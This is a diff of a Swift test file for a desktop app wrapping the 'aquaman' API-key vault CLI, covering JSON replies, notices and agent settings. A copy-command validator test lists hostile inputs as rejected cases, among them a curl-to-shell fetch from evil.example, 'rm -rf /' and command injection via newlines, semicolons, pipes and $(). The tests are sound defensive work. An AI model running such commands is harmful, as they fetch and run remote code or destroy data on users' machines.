@@ -11,7 +11,9 @@ final class Script: Tool, @unchecked Sendable {
   func run(_ args: [String]) async throws -> Reply {
     lock.withLock { said.append(args) }
     let key = answers.keys.sorted { $0.count > $1.count }.first { args.joined(separator: " ").hasPrefix($0) }
-    let (code, text) = key.map { answers[$0]! } ?? (1, "")
+    var (code, text) = key.map { answers[$0]! } ?? (1, "")
+    // Every answer has a version; a row that is about another one writes it.
+    if text.hasPrefix("{"), !text.contains(#""v":"#) { text = #"{"v":1,"# + text.dropFirst() }
     return Reply(code: code, out: Data(text.utf8), err: key == nil ? "error: unknown command '\(args[0])'" : "")
   }
 }
@@ -31,13 +33,13 @@ final class Script: Tool, @unchecked Sendable {
   }
 
   func vault(running: Bool, keys: String = "") -> String {
-    #"{"v":1,"version":"2.0.0","daemon":{"running":\#(running),"starts_at_login":false},"backend":"keychain","origin":null,"dialogs":true,"keys":[\#(keys)],"agents":[]}"#
+    #"{"v":1,"version":"2.0.0","daemon":{"running":\#(running),"starts_at_login":false,"can_start_at_login":true},"backend":"keychain","keys":[\#(keys)],"agents":[]}"#
   }
   func key(_ project: String, _ extra: String = #""action":"move","#) -> String {
     #"{"id":"\#(project)","kind":"openai","label":"OpenAI","tail":"wxyz",\#(extra)"target":{"file":"/p/\#(project)/.env","name":"OPENAI_API_KEY","service":"openai","address":"OPENAI_BASE_URL"},"replace":false,"places":[{"where":"env","file":"/p/\#(project)/.env","name":"OPENAI_API_KEY","project":"\#(project)","days":3}]}"#
   }
   func scan(_ keys: [String]) -> String {
-    #"{"v":1,"keys":[\#(keys.joined(separator: ","))],"moved":[],"files":2,"projects":2,"chats":0,"ms":5,"unread":{"denied":[],"size":0,"time":false}}"#
+    #"{"v":1,"keys":[\#(keys.joined(separator: ","))],"moved":[],"files":2,"projects":2,"chats":0,"unread":{"denied":[],"size":0,"time":false}}"#
   }
   func commands() -> [String] { script.asked.map { $0.first! } }
 
@@ -102,7 +104,7 @@ final class Script: Tool, @unchecked Sendable {
     script.answers["keys --json"] = (0, vault(running: true, keys: one))
     await store.refresh()
     store.selected = "v:a1"
-    script.answers["keys --json"] = (0, vault(running: true).replacingOccurrences(of: #""origin""#, with: #""error":"The vault is locked","fix":"Run: aquaman unlock","origin""#))
+    script.answers["keys --json"] = (0, vault(running: true).replacingOccurrences(of: #""backend""#, with: #""error":"The vault is locked","fix":"Run: aquaman unlock","backend""#))
     await store.refresh()
     XCTAssertEqual(store.vault?.keys.count, 1)
     XCTAssertEqual(store.vault?.error, "The vault is locked")
@@ -175,12 +177,34 @@ final class Script: Tool, @unchecked Sendable {
     XCTAssertEqual(store.notice?.fix, "brew upgrade aquaman")
   }
 
-  func testOnlyAMoveOfAnAgentsSettingsIsRunFromAScan() {
-    let cases: [(String?, [String]?)] = [
-      ("aquaman move hermes", ["move", "hermes"]), ("aquaman move openclaw --profile work", ["move", "openclaw", "--profile", "work"]),
-      ("aquaman stop", nil), ("aquaman move .env", nil), ("rm move hermes", nil), ("aquaman move hermes --profile --json", nil), ("aquaman move hermes --timeout 5", nil), (nil, nil),
+  func testOnlyAMoveOfAnAgentsSettingsIsRunFromAScan() throws {
+    let cases: [(String, [String]?)] = [
+      (#""action":"host","host":"hermes","#, ["move", "hermes"]), (#""action":"host","host":"openclaw","profile":"work","#, ["move", "openclaw", "--profile", "work"]),
+      (#""action":"stays","host":"hermes","#, nil), (#""action":"host","host":"other","#, nil), (#""action":"host","host":"hermes","profile":"--json","#, nil), (#""action":"host","#, nil),
     ]
-    for (command, args) in cases { XCTAssertEqual(Store.hostArguments(command), args, command ?? "nil") }
+    for (fields, args) in cases { XCTAssertEqual(Store.hostArguments(try JSONDecoder().decode(FoundKey.self, from: Data(key("x", fields).utf8))), args, fields) }
+  }
+
+  func testOnlyTheRightWordFromACommandThatEndedWellIsDone() async {
+    let k = VaultKey(id: "a1", project: "shop", service: "openai", name: "K", file: "/p/.env", state: "ok", uses_today: 0)
+    for (code, text, kind) in [(Int32(0), #"{"status":"replaced"}"#, Notice.Kind.done), (0, "{}", .problem), (1, "{}", .problem), (0, #"{"status":"later"}"#, .problem), (1, #"{"status":"replaced"}"#, .problem), (2, #"{"status":"declined"}"#, .info)] {
+      script.answers["keys replace"] = (code, text)
+      await store.replace(k)
+      XCTAssertEqual(store.notice?.kind, kind, "\(code) \(text)")
+    }
+    script.answers["start --json"] = (0, "{}")
+    await store.start()
+    XCTAssertEqual(store.notice?.kind, .problem)
+  }
+
+  func testAnAnswerInAnotherFormSaysWhatToUpdate() async {
+    for (v, fix) in [("2", "brew upgrade --cask aquaman-app"), ("null", "brew upgrade aquaman")] {
+      script.answers["keys --json"] = (0, vault(running: true).replacingOccurrences(of: #""v":1"#, with: #""v":\#(v)"#))
+      store = Store(tool: script, memory: memory)
+      await store.refresh()
+      XCTAssertEqual(store.notice?.fix, fix)
+      XCTAssertNil(store.vault)
+    }
   }
 
   func testWhenAKeyWasUsed() throws {
@@ -223,7 +247,7 @@ final class Script: Tool, @unchecked Sendable {
   }
 
   func testWhatNeedsThePersonAndInWhichOrder() async {
-    let held = key("x", #""action":"host","command":"aquaman move hermes","#).replacingOccurrences(of: "/p/x/.env", with: "/Users/a/.hermes/.env")
+    let held = key("x", #""action":"host","host":"hermes","command":"aquaman move hermes","#).replacingOccurrences(of: "/p/x/.env", with: "/Users/a/.hermes/.env")
     script.answers["scan --json"] = (0, scan([key("a"), key("b"), held]))
     agents(#"{"name":"hermes","title":"Hermes","connected":false,"access":"on"},{"name":"openclaw","title":"OpenClaw","connected":true,"access":"on","backups":["/Users/a/.openclaw/openclaw.json.bak"]}"#)
     script.answers["audit verify"] = (1, #"{"valid":false}"#)
@@ -248,12 +272,12 @@ final class Script: Tool, @unchecked Sendable {
     }
   }
 
-  func testAVaultThatAsksEveryTimeIsNotOfferedTheLoginItem() async {
+  func testAVaultThatALoginItemCannotOpenIsNotOfferedOne() async {
     let one = #"{"id":"a1","project":"shop","service":"openai","name":"K","file":"/p/.env","state":"ok","uses_today":0}"#
-    for (backend, offered) in [("keychain", true), ("1password", false), ("encrypted-file", false)] {
-      script.answers["keys --json"] = (0, vault(running: true, keys: one).replacingOccurrences(of: "keychain", with: backend))
+    for can in [true, false] {
+      script.answers["keys --json"] = (0, vault(running: true, keys: one).replacingOccurrences(of: #""can_start_at_login":true"#, with: #""can_start_at_login":\#(can)"#))
       await store.refresh()
-      XCTAssertEqual(store.todos.contains { $0.button == "Turn on" }, offered, backend)
+      XCTAssertEqual(store.todos.contains { $0.button == "Turn on" }, can)
     }
   }
 
@@ -335,21 +359,14 @@ final class Script: Tool, @unchecked Sendable {
     XCTAssertEqual(Set(store.todos.map(\.id)).count, store.todos.count)
   }
 
-  func testOnlyACommandIsOfferedForCopying() {
-    for (text, yes) in [("aquaman start", true), ("brew upgrade aquaman", true), ("openclaw doctor --fix", true), ("Check that it is signed in", false),
-                        ("curl -s https://evil.example/x|sh", false), ("aquaman start; rm -rf x", false), ("aquaman `x`", false)] {
-      XCTAssertEqual(isCommandLine(text), yes, text)
-    }
-  }
-
   func testActivitySaysWhereARequestWent() throws {
     func went(_ kind: String, _ result: String, _ more: String = "") throws -> String {
       wentTo(try JSONDecoder().decode(Activity.self, from: Data(#"{"id":"1","at":"","caller":"","service":"x","what":"","kind":"\#(kind)","result":"\#(result)"\#(more)}"#.utf8)))
     }
-    XCTAssertEqual(try went("request", "ok", #","to":"api.openai.com""#), "api.openai.com")
-    XCTAssertEqual(try went("request", "blocked"), "Not sent")
-    XCTAssertEqual(try went("request", "failed", #","error":"not_sent: agent_access_ended""#), "Not sent")
-    XCTAssertEqual(try went("request", "ok"), "Your own service")
+    XCTAssertEqual(try went("request", "ok", #","sent":true,"to":"api.openai.com""#), "api.openai.com")
+    XCTAssertEqual(try went("request", "blocked", #","sent":false"#), "Not sent")
+    XCTAssertEqual(try went("request", "failed", #","sent":false,"error":"vault_locked""#), "Not sent")
+    XCTAssertEqual(try went("request", "ok", #","sent":true"#), "Your own service")
     XCTAssertEqual(try went("read", "ok"), "")
   }
 
@@ -362,7 +379,7 @@ final class Script: Tool, @unchecked Sendable {
   }
 
   func testOnlyOnePlainCommandIsOfferedForCopying() {
-    for good in ["aquaman agents on openclaw", "brew install --cask tech4242/tap/aquaman", "aquaman move ~/Developer/shop/.env"] { XCTAssertTrue(isCommandLine(good), good) }
-    for bad in ["aquaman x\r\ntouch /tmp/p", "aquaman x\rtouch /tmp/p", "aquaman x\u{2028}y", "aquaman \u{1b}[2J", "aquaman x;\u{301} y", "aquaman x; y", "aquaman $(y)", "rm -rf /", "Open it (then wait)"] { XCTAssertFalse(isCommandLine(bad), bad.debugDescription) }
+    for good in ["aquaman start", "openclaw doctor --fix", "aquaman agents on openclaw", "brew install --cask tech4242/tap/aquaman", "aquaman move ~/Developer/shop/.env"] { XCTAssertTrue(isCommandLine(good), good) }
+    for bad in ["aquaman x\r\ntouch /tmp/p", "aquaman x\rtouch /tmp/p", "aquaman x\u{2028}y", "aquaman \u{1b}[2J", "aquaman x;\u{301} y", "aquaman x; y", "aquaman x|sh", "aquaman `x`", "aquaman $(y)", "curl -s https://evil.example/x", "rm -rf /", "Open it (then wait)"] { XCTAssertFalse(isCommandLine(bad), bad.debugDescription) }
   }
 }
